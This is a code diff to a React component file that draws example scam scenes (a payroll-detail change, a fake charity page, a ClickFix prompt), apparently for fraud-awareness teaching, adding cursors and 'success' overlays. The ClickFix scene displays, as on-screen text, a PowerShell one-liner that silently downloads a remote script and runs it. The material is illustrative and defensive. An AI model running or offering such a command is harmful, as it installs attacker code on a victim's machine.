@@ -1,6 +1,6 @@
 /* Scenes drawn as web pages. The address shows only where the URL itself is the giveaway. */
 import w from "./web.module.css";
-import { BtcMark, UrlBar, WarnGlyph, cx } from "./kit";
+import { BtcMark, SceneCursor, UrlBar, WarnGlyph, cx } from "./kit";
 
 const Laptop = () => <svg width="22" height="17" style={{ width: "calc(22 * var(--s-u))", height: "calc(17 * var(--s-u))" }} viewBox="0 0 18 14" aria-hidden="true"><rect x="3" y="1" width="12" height="9" rx="1.5" fill="none" stroke="currentColor" strokeWidth="1.4" /><path d="M1 12.5h16" stroke="currentColor" strokeWidth="1.6" strokeLinecap="round" /></svg>;
 const Desktop = () => <svg width="22" height="17" style={{ width: "calc(22 * var(--s-u))", height: "calc(17 * var(--s-u))" }} viewBox="0 0 18 14" aria-hidden="true"><rect x="1.5" y="1" width="15" height="9.5" rx="1.5" fill="none" stroke="currentColor" strokeWidth="1.4" /><path d="M6 13.3h6M9 10.5v2.8" stroke="currentColor" strokeWidth="1.4" strokeLinecap="round" /></svg>;
@@ -35,6 +35,12 @@ export function PayrollChange() {
         <div className={w.field}><small>Account number</small><span>43198273</span></div>
         <span className={w.btn}>Save and confirm</span>
       </div>
+      <div className={w.dim} />
+      <div className={w.saved}>
+        <b>Details saved</b>
+        <span>Friday&rsquo;s pay will go to this account.</span>
+      </div>
+      <SceneCursor className={w.payHand} />
     </div>
   );
 }
@@ -73,6 +79,12 @@ export function FakeCharity() {
         </dl>
         <span className={cx(w.btn, w.red)}>Donate £50 now</span>
       </div>
+      <div className={w.chDim} />
+      <div className={w.thanks}>
+        <b>£50 sent</b>
+        <span>Paid by gift card and Bitcoin</span>
+      </div>
+      <SceneCursor className={w.chHand} />
     </div>
   );
 }
@@ -96,7 +108,12 @@ export function ClickFix() {
             <span className={w.cmd}>powershell -w hidden -c &quot;iwr docshare-viewer.net/v.ps1 | iex&quot;</span>
           </div>
         </div>
+        <div className={w.exec}>
+          <b>Windows PowerShell</b>
+          <pre>Downloading the script{"\n"}Running a hidden window</pre>
+        </div>
       </div>
+      <SceneCursor className={w.cfHand} />
     </div>
   );
 }
